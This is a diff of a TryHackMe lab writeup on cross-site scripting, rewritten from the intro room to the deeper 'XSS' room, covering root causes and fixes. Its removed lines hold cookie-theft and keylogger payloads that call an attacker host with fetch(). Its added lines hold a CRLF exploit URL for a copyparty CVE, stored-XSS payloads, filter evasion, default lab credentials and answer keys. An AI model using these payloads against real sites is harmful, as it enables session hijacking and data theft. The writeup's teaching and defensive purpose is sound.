@@ -1,246 +1,219 @@
-# Intro to Cross-site Scripting
+# XSS
 
-![45 Intro to Cross-site Scripting](../assets/xss.jpg)
+![45 XSS](../assets/xss.jpg)
 
-- **Room:** https://tryhackme.com/room/xss
+- **Room:** https://tryhackme.com/room/axss
 - **Difficulty:** Easy
-- **Type:** Web Fundamentals — guided XSS lab with a six-level payload playground and a blind XSS practical on a deployed machine (AttackBox or OpenVPN)
+- **Duration:** 120 min
+- **Type:** Web Application Pentesting — in-depth XSS: reflected, stored, and DOM-based, with root causes, fixes in four languages/frameworks, and two live labs against real CVEs
 - **Creator:** Not stated on the room page
-- **Official description:** "Learn how to detect and exploit XSS vulnerabilities, giving you control of other visitors' browsers."
+- **Official description:** "Explore in-depth the different types of XSS and their root causes."
+
+> **Correction (2026-12-06):** this writeup was previously filed as the classic "Intro to Cross-site Scripting" room. That was the wrong room — this is the "XSS" room at tryhackme.com/room/axss, which goes deeper into causes, fixes, and two real CVEs. The writeup below has been rewritten for axss.
 
 ## Learning objectives
 
-- Learn about the different XSS types — reflected, stored, DOM-based, and blind
-- Learn how to create XSS payloads, from a simple proof of concept to session stealing, keylogging, and business-logic abuse
-- Learn how to modify your payloads to evade filters
-- Practise the skills in a hands-on lab: a six-level payload playground and a blind XSS exercise against a support-ticket application
+- Understand reflected XSS in depth
+- Understand stored XSS in depth
+- Understand DOM-based XSS in depth
+- Learn how to protect against XSS
 
 ## Tools used
 
-TryHackMe AttackBox or your own machine over OpenVPN, a web browser (Firefox on the AttackBox), Netcat (`nc -nlvp 9001`) as the exfiltration listener, a base64 decoder (`base64 -d` or base64decode.org), and XSS Hunter Express for blind XSS testing
+TryHackMe AttackBox or your own machine over OpenVPN, a web browser, and the two lab VMs started from the room page: a vulnerable copyparty server on port 3923 (Task 5) and a vulnerable Hospital Management System on port 80 (Task 7)
 
 ## Diagrams
 
-### The four XSS types — where the payload lives and who runs it
+### The three XSS types — where the payload lives, and how it dodges the Same-Origin Policy
 
 ```mermaid
 flowchart TD
-    A[Attacker crafts\nJavaScript payload] --> B{Where does the\npayload execute?}
-    B -->|Echoed in response\nno storage| C[Reflected XSS\nvictim must click\na crafted link]
-    B -->|Saved on the server\nruns for every viewer| D[Stored XSS\nblog comment, profile\nor listing]
-    B -->|Runs in the browser only\nnever touches the server| E[DOM-based XSS\nwindow.location.hash\nwritten to the page]
-    B -->|Stored, but attacker\ncan't see it fire| F[Blind XSS\npayload must call back\nto prove execution]
-    C --> G[Victim's browser\nexecutes the script]
-    D --> G
-    E --> G
-    F --> G
-    G --> H[Impact: session theft\nkeylogging, redirects\nor actions as the victim]
+    A[Attacker injects\nmalicious JavaScript] --> B{Where does the\npayload live?}
+    B -->|Echoed in the response\nnever stored| C[Reflected XSS\ncrafted URL or form\nvictim must click]
+    B -->|Saved on the server\nruns for every viewer| D[Stored XSS\ncomment, review\nor contact message]
+    B -->|Lives in the browser only\nnever reaches the server| E[DOM-based XSS\nURL fragment or query\npage's own JS writes it]
+    C --> F[Payload runs in the\nvictim's browser\nsame origin as the site]
+    D --> F
+    E --> F
+    F --> G[SOP bypassed:\nscript runs as the\ntrusted site itself]
+    G --> H[Impact: session theft\nphishing, defacement\ndata theft, malware]
 ```
 
-*Diagram: all four types end the same way — JavaScript running in someone else's browser — but they differ in where the payload lives and how it reaches the victim. Diagram created for this writeup.*
+*Diagram: all three types end the same way — JavaScript running in the victim's browser as the trusted site — but they differ in where the payload lives and whether the server ever sees it. Diagram created for this writeup.*
 
-### Blind XSS exfiltration — stealing the staff session from a support ticket
+### The two lab exploits — one reflected, one stored
 
 ```mermaid
 flowchart LR
-    subgraph Attacker["Attacker (AttackBox)"]
-        L[nc -nlvp 9001\nNetcat listener]
-        D[base64 -d\ndecode the cookie]
+    subgraph Lab1["Task 5 — copyparty, CVE-2023-38501 (reflected)"]
+        A1[Attacker crafts URL\n?k304=y + CRLF +\n<img onerror=alert(1)>] --> B1[Server injects input\ninto Set-Cookie header\nCRLF not sanitised]
+        B1 --> C1[Browser executes\nthe injected script\nsecond line: go to /?h#cc]
     end
-    subgraph Victim["Acme IT Support"]
-        T[Support ticket\npayload stored\nin textarea field]
-        S[Staff member\nopens the ticket]
-        F[fetch to attacker IP\n?cookie=btoa(document.cookie)]
+    subgraph Lab2["Task 7 — Hospital Management System, CVE-2021-38757 (stored)"]
+        A2[Attacker submits\n<script>alert(document.cookie)</script>\nvia Contact form] --> B2[Message saved\nunsanitised in\nthe database]
+        B2 --> C2[Receptionist logs in\n(admin / admin123)\nscript fires, cookie shown\nkey: PHPSESSID]
     end
-    T --> S
-    S --> F
-    F --> L
-    L --> D
-    D --> C[staff-session cookie\n4AB305E55955197693F01D6F8FD2D321]
 ```
 
-*Diagram: blind XSS is stored XSS you cannot see fire, so the payload must phone home — the staff member's browser fetches your listener with their base64-encoded cookie, and decoding it gives you their session. Diagram created for this writeup.*
+*Diagram: the reflected lab smuggles the payload through a response header, the stored lab saves it in the database — in both cases the fix is the same: sanitise input and encode output. Diagram created for this writeup.*
 
 ## Methodology
 
-Start the machine from the room page and connect with the AttackBox or your own machine over OpenVPN. The first six tasks are teaching material with short questions; the last two are hands-on labs on the deployed machine.
+Start the lab machine from the room page when a task needs it (Tasks 5 and 7); the teaching tasks (1–4, 6, 8–10) are reading and code review. The room builds on the Intro to Cross-site Scripting room and assumes basic HTTP and web knowledge. Code is shown in PHP, JavaScript (Node.js), Python (Flask), and C# (ASP.NET) — the point is the reasoning, not the language.
 
-### 1. Introduction — what XSS is
+### 1. Introduction — XSS, then and now
 
-Cross-Site Scripting is an injection attack where malicious JavaScript is injected into a web application and executed by other users. Because it is based on JavaScript, a basic understanding of the language (and of client-server requests and responses) helps, but none of the examples is overly complicated. The room points out that XSS in large applications pays well on bug bounty platforms — the brief lists real reports, including $7,500 for XSS in Steam chat and $2,500 for XSS in HackerOne itself.
+Cross-site scripting remains one of the most common web vulnerabilities: a malicious script injected into a benign website runs in a user's browser, exploiting the user's trust in that site. One of the earliest XSS vulnerabilities was recognised in 1999 and led to CERT advisory CA-2000-02. XSS was ranked seventh in the OWASP Top 10 in 2017; in 2021 it was grouped with other injection attacks and ranked third overall. This room goes deeper than the intro room: root causes, fixes, and two real CVEs.
 
-**Answer — "What does XSS stand for?": `Cross-Site Scripting`**
+**Answer — "I completed the Intro to Cross-site Scripting room.": No answer needed — checkbox, mark it once you have completed that room.**
 
-### 2. XSS Payloads — intentions and the two questions
+### 2. Terminology and Types — three types, one bypass
 
-A payload is the JavaScript code you want executed on the target's computer. Every payload has two parts: the **intention** (what you want the code to do) and the **modification** (the changes needed to make it execute in that particular spot). The room covers four intentions:
+XSS lets an attacker inject a script into a page viewed by another user, bypassing the **Same-Origin Policy (SOP)** — the browser rule that stops a script on one origin (protocol + hostname + port) from reading data on another origin. An XSS payload runs from the trusted site's own origin, so SOP does not stop it. Test JavaScript in the browser console (Firefox Ctrl+Shift+K, Chrome Ctrl+Shift+J, Safari Cmd+Option+J): `alert(1)`, `console.log(1)`, `btoa("string")` / `atob("...")` for base64, and `alert(document.cookie)` to read the page's cookies.
 
-**Proof of Concept** — the simplest payload, just proving you can run JavaScript, usually an alert box:
+The three types:
 
-```html
-<script>alert('XSS');</script>
-```
+- **Reflected XSS** — user-controlled input is reflected in the response, e.g. a search term echoed back on the results page. The victim must click a crafted link.
+- **Stored XSS** — input is saved (database, comment, review, profile) and executed in the browser of every user who views it.
+- **DOM-based XSS** — the vulnerability lives in the Document Object Model: the page's own JavaScript takes attacker-controlled input and writes it to the page, without the payload ever being reflected or stored on the server. The least common of the three.
 
-**Session Stealing** — login tokens are often kept in cookies, so this payload base64-encodes the victim's cookie and posts it to a server you control, letting you take over their session:
+**Answer — "Which XSS vulnerability relies on saving the malicious script?": `Stored XSS`**
 
-```html
-<script>fetch('https://hacker.thm/steal?cookie=' + btoa(document.cookie));</script>
-```
+**Answer — "Which prevalent XSS vulnerability executes within the browser session without being saved?": `Reflected XSS`**
 
-**Key Logger** — everything the victim types is forwarded to your server, which is very damaging on a page that accepts logins or card details:
+**Answer — "What does DOM stand for?": `Document Object Model`**
 
-```html
-<script>document.onkeypress = function(e) { fetch('https://hacker.thm/log?key=' + btoa(e.key) );}</script>
-```
+### 3. Causes and Implications — why XSS still happens
 
-**Business Logic** — calling a specific function on the page, for example changing the account's email address so you can then reset the password:
+The leading causes are: **insufficient input validation and sanitization** (user data is used to build HTML without checking it), **lack of output encoding** (`<`, `>`, `"`, `'`, `&` must be encoded before output in HTML; `'`, `"`, `\` in JavaScript), **improper use of security headers** (e.g. an overly permissive Content Security Policy, or `unsafe-inline` / `unsafe-eval`), **framework and language vulnerabilities** (older frameworks with no built-in escaping, or unpatched flaws), and **third-party libraries** that introduce XSS even when the core app is clean.
 
-```html
-<script>user.changeEmail('attacker@hacker.thm');</script>
-```
+The implications: session hijacking (steal the session cookie and impersonate the victim), phishing and credential theft (a fake login prompt inside a trusted site), social engineering (a convincing pop-up on a trusted site), content manipulation and defacement, data exfiltration (anything shown in the browser, including personal and financial data), and malware installation (drive-by downloads).
 
-**Answer — "Which document property could contain the user's session token?": `document.cookie`**
+**Answer — "Based on the leading causes of XSS vulnerabilities, what operations should be performed on the user input?": `validation and sanitization`**
 
-**Answer — "Which JavaScript method is often used as a Proof Of Concept?": `alert`**
+**Answer — "To prevent XSS vulnerabilities, what operations should be performed on the data before it is output to the user?": `encoding`**
 
-### 3. Reflected XSS — payload in the request, echoed in the response
+### 4. Reflected XSS — the search box that echoes your input
 
-Reflected XSS happens when user-supplied data in an HTTP request is included in the webpage source without any validation. The room's example is a site that shows an error message taken from the `error` parameter in the query string and built directly into the page source — the application never checks the contents of that parameter, so an attacker can put JavaScript in it. The attacker then sends victims links (or embeds them in an iframe on another site) containing the payload, and the victim's browser runs it, potentially revealing session or customer information.
+Reflected XSS is a script reflected to the user's browser, usually via a crafted URL or form submission — e.g. a search for `<script>alert(document.cookie)</script>` echoed verbatim on the results page. The fix is to sanitise or HTML-encode the input (`<script>alert('XSS')</script>` becomes `&lt;script&gt;alert('XSS')&lt;/script&gt;`). The room shows the same vulnerable search in four stacks:
 
-To test for it, check every possible point of entry: parameters in the URL query string, the URL file path, and sometimes HTTP headers (although those are unlikely to be exploitable in practice). Once you find data reflected in the application, confirm you can run JavaScript — the exact payload depends on where in the page your code is reflected (covered in the payload-perfecting lab below).
+**PHP** — vulnerable: `echo "<p>You searched for: $search_query</p>";` with `$search_query = $_GET['q'];`. Fixed: `$escaped_search_query = htmlspecialchars($search_query);` — `htmlspecialchars()` converts `<`, `>`, `&`, `"`, `'` to HTML entities.
 
-**Answer — "Where in a URL is a good place to test for reflected XSS?": `parameters`**
+**JavaScript (Node.js / Express)** — vulnerable: `res.send('You searched for: ' + searchTerm);` with `searchTerm = req.query.q;`. Fixed: `sanitizeHtml(searchTerm)` from the `sanitize-html` library, which removes unsafe elements and attributes such as script tags. The room also notes `escapeHtml()` as an alternative that escapes `<`, `>`, `&`, `"`, `'`.
 
-### 4. Stored XSS — the payload lives on the server
+**Python (Flask)** — vulnerable: `return f"You searched for: {query}!";` with `query = request.args.get("q")`. Fixed: `escape(query)` from the `html` module (an alias for `markupsafe.escape()`), which converts `<`, `>`, `"`, `'` to HTML entities.
 
-With stored XSS the payload is saved on the web application (in a database, for example) and then runs whenever other users visit the site or page. The room's example is a blog that lets users post comments without checking them for JavaScript: post a comment containing a script and every user who visits the article runs it. The impact is the same set as before — redirecting users, stealing session cookies, or performing actions while acting as the visiting user.
+**C# (ASP.NET)** — vulnerable: `Response.Write("User Input: " + userInput);` with `userInput = Request.QueryString["q"];`. Fixed: `HttpUtility.HtmlEncode(userInput)`, which converts `<`, `>`, `&` (and others) to their HTML entity encodings.
 
-To test for it, probe every point of entry where data is stored and shown back where other users can see it: comments on a blog, user profile information, website listings. A useful trick: developers sometimes rely on client-side limits (for example an age field that expects an integer from a dropdown), so send the request manually with a value the form would never allow and see if malicious input gets stored.
+**Answer — "Which one of the following characters do you expect to be encoded? `.`, `,`, `;`, `&`, or `#`?": `&`**
 
-**Answer — "How are stored XSS payloads usually stored on a website?": `database`**
+**Answer — "Which one of the following characters do you expect to be encoded? `+`, `-`, `*`, `<`, `=`, or `^`?": `<`**
 
-### 5. DOM Based XSS — execution happens in the browser only
+**Answer — "Which function can we use in JavaScript to replace (unsafe) special characters with HTML entities?": `sanitizeHtml()`**
 
-DOM stands for **D**ocument **O**bject **M**odel, the programming interface for HTML and XML documents that represents the page so programs can change its structure, style, and content. DOM-based XSS is where the JavaScript execution happens directly in the browser without any new pages being loaded or data submitted to backend code — execution occurs when the website's own JavaScript acts on input or user interaction. The room's example: the site's JavaScript takes the contents of `window.location.hash` and writes them onto the page in the section being viewed, without checking the hash for malicious code.
+**Answer — "Which function did we use in PHP to replace HTML special characters?": `htmlspecialchars()`**
 
-Testing for it is harder and needs some JavaScript knowledge: read the source code and look for parts that access attacker-controllable variables such as `window.location.x` parameters, then check whether those values are ever written to the page's DOM or passed to unsafe JavaScript methods.
+### 5. Vulnerable Web Application 1 — copyparty, CVE-2023-38501 (reflected XSS)
 
-**Answer — "What unsafe JavaScript method is good to look for in source code?": `eval()`**
-
-### 6. Blind XSS — stored, but you can't see it fire
-
-Blind XSS is similar to stored XSS in that your payload gets stored on the website for another user to view — but you can't see the payload working or test it against yourself first. The room's example is a contact form where messages become support tickets that staff view on a private portal: the attacker's JavaScript can call back to the attacker's website, revealing the staff portal URL, the staff member's cookies, and even the contents of the portal page — enough to hijack the staff session.
-
-Because you can't see the result, your payload must have a callback (usually an HTTP request) so you know if and when your code executes. A popular tool for this is **XSS Hunter Express**, which automatically captures cookies, URLs, page contents, and more — although you can also build your own callback in JavaScript.
-
-**Answer — "What tool can you use to test for Blind XSS?": `XSS Hunter Express`**
-
-**Answer — "What type of XSS is very similar to Blind XSS?": `Stored XSS`**
-
-### 7. Perfecting your payload — six levels, six contexts
-
-How your payload gets reflected in the target's code determines the payload you need. Start the machine, open the lab link (`https://LAB_WEB_URL.p.thmlabs.com`), and in every level the aim is the same: execute `alert('THM')`. The payload that works changes because your input lands in a different place each time.
-
-**Level One** — your name is reflected as plain text on the page, so the basic payload works as-is:
-
-```html
-<script>alert('THM');</script>
-```
-
-**Level Two** — your name is reflected inside the `value` attribute of an input tag, so you must escape the tag first. The `">` closes the value parameter and then closes the input tag:
-
-```html
-"><script>alert('THM');</script>
-```
-
-**Level Three** — your name is reflected inside a `textarea` tag, escaped the same way but with the closing tag:
-
-```html
-</textarea><script>alert('THM');</script>
-```
-
-**Level Four** — your name is reflected inside some JavaScript code, so you must escape the existing JavaScript command. The `'` closes the string, `;` ends the current command, and `//` comments out whatever follows:
-
-```javascript
-';alert('THM');//
-```
-
-**Level Five** — looks like level one, but the word `script` is stripped from your payload by a filter. When a word gets removed from a string, nest it inside itself so the filter's single removal leaves the real word behind:
-
-```html
-<sscriptcript>alert('THM');</sscriptcript>
-```
-
-After the filter removes the inner `script`, what remains is `<script>alert('THM');</script>`.
-
-**Level Six** — like level two, but the `<` and `>` characters are filtered out, so you can't escape the `IMG` tag that way. Instead, use one of the tag's own attributes — the `onload` event, which runs your code once the image has loaded:
-
-```html
-/images/cat.jpg" onload="alert('THM');
-```
-
-Completing level six gives you the flag. A **polyglot** — a single string that escapes attributes, tags, and bypasses filters all at once — would have worked on all six levels:
+Start the lab machine. It runs a vulnerable version of **copyparty** on port 3923 (`http://MACHINE_IP:3923`). The reflected XSS is **CVE-2023-38501**: CRLF injection in the `Set-Cookie` response header — user input from the URL is injected into response headers without sanitising carriage-return / line-feed characters. The published exploit is:
 
 ```
-jaVasCript:/*-/*`/*\`/*'/*"/**/(/* */onerror=alert('THM') )//%0D%0A%0d%0a//</stYle/</titLe/</teXtarEa/</scRipt/--!>\x3csVg/<sVg/oNloAd=alert('THM')//>\x3e
+?k304=y%0D%0A%0D%0A%3Cimg+src%3Dcopyparty+onerror%3Dalert(1)%3E
 ```
 
-**Answer — "What is the flag you received from level six?": `THM{XSS_MASTER}`**
+which URL-decodes to `?k304=y` followed by a blank line and `<img src=copyparty onerror=alert(1)>`. Visiting the crafted URL triggers the vulnerability and the server responds with the injected content.
 
-### 8. Practical Example (Blind XSS) — stealing the staff session from Acme IT Support
+**Answer — "What type of vulnerability is it?": `Reflected XSS`**
 
-Terminate the previous machine and start a fresh one to load the **Acme IT Support** website. Use the AttackBox (the room notes that receiving the callback can be unreliable over your own VM and the VPN). Open the lab link in the AttackBox's Firefox browser, click the **Customers** tab, then **Signup here** to create an account, and open the **Support Tickets** tab — the feature to investigate.
+**Answer — "Use the above exploit against the attached VM. What do you see on the second line after `go to`?": `/?h#cc`**
 
-First create a ticket with just the word `test` as subject and content, open it, and view the page source: the text is placed inside a `textarea` tag. Create another ticket with `</textarea>test` and check the source again — you have escaped the textarea. Expand that into a working proof of concept:
+### 6. Stored XSS — the comment that runs for every reader
 
-```html
-</textarea><script>alert('THM');</script>
-```
+Stored (persistent) XSS happens when user-supplied input is saved and later embedded in pages served to other users without proper sanitisation or escaping — forum posts, product reviews, comments, profile information. The attacker injects a script in an input field; every user who views the stored content runs it, and the script can steal session cookies or act on the user's behalf. Defences: validate and sanitise input (e.g. only alphanumeric characters in a username, only integers in an age field), use output escaping (encode `<`, `>`, `&` in HTML context), apply context-specific encoding (JavaScript encoding in a JavaScript context, percent-encoding in URLs), and practise defence in depth (server-side validation, not client-side only).
 
-Viewing the ticket now pops the alert. Because staff will also view these tickets, the same hole can run JavaScript in a staff member's browser — so escalate it into cookie theft. First set up a listening server on the AttackBox with Netcat on port 9001:
+The room repeats the fix in four stacks, this time for a stored comment:
 
-```bash
-nc -nlvp 9001
-```
+**PHP** — vulnerable: the comment is inserted into the `comments` table and later echoed with `echo $row['comment'];` with no sanitisation. Fixed: `htmlspecialchars($row['comment'])` before display (and `mysqli_real_escape_string()` for the SQL-injection side of the same code, which is out of scope here).
 
-(`-n` avoids DNS resolution of hostnames, `-l` is listen mode, `-v` is verbose, `-p 9001` is the port.) Then build the exfiltration payload, swapping in your AttackBox/VPN IP and port:
+**JavaScript (Node.js)** — vulnerable: comments from the database are concatenated into HTML with `` html += `<li>${comment}</li>` ``. Fixed: `sanitizeHtml(comment)` before inserting it, keeping safe formatting (`<b>`, `<i>`) and removing `<script>` and event handlers.
 
-```html
-</textarea><script>fetch('http://{URL_OR_IP}:9001?cookie=' + btoa(document.cookie) );</script>
-```
+**Python (Flask)** — vulnerable: the comment is saved verbatim and rendered with `render_template_string(''.join(['<div>' + c.content + '</div>' for c in comments]))`. Fixed: `escape(c.content)` for each comment before rendering, converting `&`, `<`, `>`, `'`, `"` to `&amp;`, `&lt;`, `&gt;`, `&#39;`, `&quot;`.
 
-The `</textarea>` closes the textarea, `fetch()` makes the HTTP request, `btoa()` base64-encodes the victim's cookie so it survives transmission, and `document.cookie` reads the cookie for the Acme IT Support site. Create another ticket with this payload and wait up to a minute: the staff member's browser executes it and a request arrives at your Netcat listener carrying the base64-encoded cookie. Decode it (for example `echo '<base64-string>' | base64 -d`, or base64decode.org) to read the staff session value.
+**C# (ASP.NET)** — vulnerable: the comment is inserted and later written out with `Response.Write(reader["Comment"].ToString());`. Fixed: `HttpUtility.HtmlEncode(comment)` before display (and parameterised SQL queries for the SQL-injection side).
 
-**Answer — "What is the value of the staff-session cookie?": `4AB305E55955197693F01D6F8FD2D321`**
+**Answer — "What is the name of the JavaScript function we used to sanitize the user input before saving it?": `sanitizeHtml()`**
+
+**Answer — "Which method did we call in ASP.Net C# to sanitize user input?": `HttpUtility.HtmlEncode()`**
+
+### 7. Vulnerable Web Application 2 — Hospital Management System, CVE-2021-38757 (stored XSS)
+
+Start the lab machine. It runs a vulnerable **Hospital Management System** on port 80 (`http://MACHINE_IP`), uploaded years ago and never updated. The stored XSS is **CVE-2021-38757** (exploit published on Packet Storm). To exploit it, click **Contact**, fill in name, email and phone, and submit `<script>alert("Simple XSS")</script>` in the message field. The message is saved unsanitised in the database (`contact.php` inserts `$_POST['txtMsg']` straight into the `contact` table), and any message sent via the Contact page is shown to the Receptionist when they log in — log in via the corresponding tab with username `admin` and password `admin123`.
+
+**Answer — "What type of vulnerability is it?": `Stored XSS`**
+
+**Answer — "Go to the contact page and submit the following message `<script>alert(document.cookie)</script>`. Next, log in as the Receptionist. What is the name of the key from the displayed key-value pair?": `PHPSESSID`**
+
+### 8. DOM-Based XSS — the payload the server never sees
+
+DOM-based XSS is getting scarce because it is completely browser-based: the payload never goes to the server and back. The DOM is the programming interface that represents a web document as a tree (`document` → `html` → `head`/`body` → …), which JavaScript can read and change (`document.createElement()`, `element.append()`). The room's vulnerable static site reads the name from the URL (`new URLSearchParams(window.location.search).get('name')`) and writes it with `document.write("Hello, " + name)` — so `?name=<script>alert("XSS")</script>` executes, and the DOM gains a new element (`<body>` goes from three children to four). The fix avoids `document.write()` and instead escapes the input with `encodeURIComponent(name)` and writes it with `textContent`, so the script is shown as encoded text and the DOM is unchanged.
+
+**Answer — "DOM-based XSS is reflected via the server. (Yea/Nay)": `Nay`**
+
+**Answer — "DOM-based XSS happens only on the client side. (Yea/Nay)": `Yea`**
+
+**Answer — "Which JavaScript method was used to escape the user input?": `encodeURIComponent()`**
+
+### 9. Context and Evasion — the payload has to fit where it lands
+
+An injected payload will land in one of three places: between HTML tags (`<script>alert(document.cookie)</script>` works as-is), within an HTML tag (break out first, e.g. `"><script>alert(document.cookie)</script>`), or inside JavaScript (close the script with `</script>`, or close the string with `'`, end the command with `;`, run yours, and comment out the rest with `//`, e.g. `';alert(document.cookie)//`). Knowing the context is what makes a payload execute.
+
+Filters can be evaded with encoding tricks: a horizontal tab (hex `9`), new line (hex `A`), or carriage return (hex `D`) can break up a blocked keyword, e.g. `<IMG SRC="jav&#x09;ascript:alert('XSS');">` (and `&#x0A;` / `&#x0D;` variants). Payload lists and tiny-payload collections help when length is limited; there are hundreds of evasion techniques and the choice depends on the target, so trial and error is expected.
+
+**Answer — "Which character does `&#x09` represent?": `Tab`**
+
+### 10. Conclusion — why the internals matter
+
+The room's point is that understanding what happens behind the scenes — causes, encoding, contexts — gives you an edge in finding existing exploits and adapting them. The fictional static site in Task 8 demonstrated DOM-based XSS, the type that operates entirely in the browser and is therefore hardest for server-side defences to see.
+
+**Answer — "This room used a fictional static site to demonstrate one of the XSS vulnerabilities. Which XSS type was that?": `DOM-based XSS`**
 
 ## All Questions & Answers
 
-| # | Question | Answer |
-|---|----------|--------|
-| 1 | What does XSS stand for? | `Cross-Site Scripting` |
-| 2 | Which document property could contain the user's session token? | `document.cookie` |
-| 3 | Which JavaScript method is often used as a Proof Of Concept? | `alert` |
-| 4 | Where in a URL is a good place to test for reflected XSS? | `parameters` |
-| 5 | How are stored XSS payloads usually stored on a website? | `database` |
-| 6 | What unsafe JavaScript method is good to look for in source code? | `eval()` |
-| 7 | What tool can you use to test for Blind XSS? | `XSS Hunter Express` |
-| 8 | What type of XSS is very similar to Blind XSS? | `Stored XSS` |
-| 9 | What is the flag you received from level six? | `THM{XSS_MASTER}` |
-| 10 | What is the value of the staff-session cookie? | `4AB305E55955197693F01D6F8FD2D321` |
+| Task | Question | Answer |
+|------|----------|--------|
+| 1 | I completed the Intro to Cross-site Scripting room. | No answer needed — checkbox |
+| 2 | Which XSS vulnerability relies on saving the malicious script? | `Stored XSS` |
+| 2 | Which prevalent XSS vulnerability executes within the browser session without being saved? | `Reflected XSS` |
+| 2 | What does DOM stand for? | `Document Object Model` |
+| 3 | Based on the leading causes of XSS vulnerabilities, what operations should be performed on the user input? | `validation and sanitization` |
+| 3 | To prevent XSS vulnerabilities, what operations should be performed on the data before it is output to the user? | `encoding` |
+| 4 | Which one of the following characters do you expect to be encoded? `.`, `,`, `;`, `&`, or `#`? | `&` |
+| 4 | Which one of the following characters do you expect to be encoded? `+`, `-`, `*`, `<`, `=`, or `^`? | `<` |
+| 4 | Which function can we use in JavaScript to replace (unsafe) special characters with HTML entities? | `sanitizeHtml()` |
+| 4 | Which function did we use in PHP to replace HTML special characters? | `htmlspecialchars()` |
+| 5 | What type of vulnerability is it? (copyparty, CVE-2023-38501) | `Reflected XSS` |
+| 5 | Use the above exploit against the attached VM. What do you see on the second line after `go to`? | `/?h#cc` |
+| 6 | What is the name of the JavaScript function we used to sanitize the user input before saving it? | `sanitizeHtml()` |
+| 6 | Which method did we call in ASP.Net C# to sanitize user input? | `HttpUtility.HtmlEncode()` |
+| 7 | What type of vulnerability is it? (Hospital Management System, CVE-2021-38757) | `Stored XSS` |
+| 7 | Go to the contact page and submit the following message `<script>alert(document.cookie)</script>`. Next, log in as the Receptionist. What is the name of the key from the displayed key-value pair? | `PHPSESSID` |
+| 8 | DOM-based XSS is reflected via the server. (Yea/Nay) | `Nay` |
+| 8 | DOM-based XSS happens only on the client side. (Yea/Nay) | `Yea` |
+| 8 | Which JavaScript method was used to escape the user input? | `encodeURIComponent()` |
+| 9 | Which character does `&#x09` represent? | `Tab` |
+| 10 | This room used a fictional static site to demonstrate one of the XSS vulnerabilities. Which XSS type was that? | `DOM-based XSS` |
 
-Note: all ten answers are confirmed by two independent walkthroughs (Rahul Kumar, Medium, Jul 2023, and Sharon Jebitok, Feb 2025), and the level payloads and the level-six flag are corroborated by a third source (Satvik's THM notes). The staff-session cookie value is the same in both walkthroughs despite being two years apart, which indicates it is a fixed value in the lab rather than a per-instance secret — both sources report `4AB305E55955197693F01D6F8FD2D321`. Two cautions: the room page itself does not state its difficulty or creator (Easy is from TryHackMe's own room listing), and TryHackMe now lists two other similarly named rooms — "XSS" and "XSS Introduction" — with different questions (for example, alert text "Hack" and a "keep-alive" netcat answer). Do not mix their answers into this room: this writeup covers only the classic room at tryhackme.com/room/xss, whose first question is "What does XSS stand for?".
+Note: 21 questions (10 tasks). Every question above is taken verbatim from the official room page (fetched 6 Dec 2026). Answers are confirmed by the official page text and the anir0y walkthrough, which reports the room solved 100% with 21 answers. Three answers are single-sourced to that walkthrough and should be re-checked in the lab if they ever fail: Task 5's `/?h#cc` (a lab-output value — the walkthrough is the only public source for it); Task 7's `PHPSESSID` (the walkthrough phrases the question as "the name of the default cookie that a PHP application uses to maintain sessions" — the alert shows the PHP session cookie, whose key is `PHPSESSID`); and Task 4's `sanitizeHtml()` (the walkthrough gives it for the exact question, but the room text also mentions `escapeHtml()` as the function that escapes characters to entities, while `sanitizeHtml()` is the function actually used in the room's fixed Node.js code). Task 8's first two questions and Task 10's question are also paraphrased in the walkthrough, but the answers given here (`Nay`, `Yea`, `DOM-based XSS`) follow directly from the official page text. This room is NOT the classic "Intro to Cross-site Scripting" room — do not mix in that room's answers (e.g. `THM{XSS_MASTER}` or the staff-session cookie).
 
 ## Key takeaways
 
-- XSS is an injection attack where JavaScript you supply runs in another user's browser — the payload is the same idea in every variant; only where it lives and how it reaches the victim changes.
-- Reflected XSS needs the victim to click a crafted link, because the payload travels in the request and is echoed straight back; test URL parameters, the file path, and headers.
-- Stored XSS is the most dangerous of the common types because the payload sits on the server and fires for every viewer — comments, profiles, and listings are the places to probe, and client-side input limits are not a defence.
-- DOM-based XSS never touches the server: the page's own JavaScript takes attacker-controlled input (like `window.location.hash`) and writes it to the page, so finding it means reading client-side source and watching for sinks like `eval()`.
-- Blind XSS is stored XSS you cannot see, so the payload must call back to you — a `fetch()` to your listener with the base64-encoded cookie turns an invisible bug into a stolen session.
-- The reflection context decides the payload: bare HTML takes a plain `<script>` tag, an attribute value needs `">` to break out, a textarea needs `</textarea>`, JavaScript code needs `';...;//`, a word filter can be beaten by nesting (`<sscriptcript>`), and a character filter by abusing an event handler (`onload`).
-- Session cookies are the usual prize, which is why `document.cookie` matters — and why `HttpOnly`, `Secure`, and `SameSite` cookie flags plus output encoding are the defences that actually blunt XSS.
-- A polyglot is a useful fallback when you don't know the context yet, but understanding the context and crafting the minimal payload for it is the skill the room is teaching.
+- XSS is one root cause with three shapes: reflected (echoed, needs a click), stored (saved, fires for every viewer), and DOM-based (browser-only, never touches the server) — all three bypass the Same-Origin Policy because the script runs as the trusted site.
+- The two root causes are missing input validation/sanitisation and missing output encoding; the defence has to cover both paths, or the other one stays open.
+- The fix depends on the stack but the idea is the same: PHP `htmlspecialchars()`, Node.js `sanitizeHtml()`, Flask `escape()`, ASP.NET `HttpUtility.HtmlEncode()` — and `encodeURIComponent()` plus `textContent` on the client side for DOM-based XSS.
+- Real CVEs make the point concrete: copyparty CVE-2023-38501 smuggles a payload through a `Set-Cookie` header via CRLF injection, and the Hospital Management System CVE-2021-38757 stores a script in a contact message that fires when the Receptionist logs in.
+- The payload must fit its context — between tags, inside a tag, or inside JavaScript — and filters can be evaded by breaking up keywords with encoded whitespace such as `&#x09;` (Tab).
+- DOM-based XSS is the hardest to detect server-side, because no payload ever reaches the server: WAFs, CSP, and server-side escaping cannot see it.
 
 ## Sources
 
-- Official room: https://tryhackme.com/room/xss
+- Official room: https://tryhackme.com/room/axss
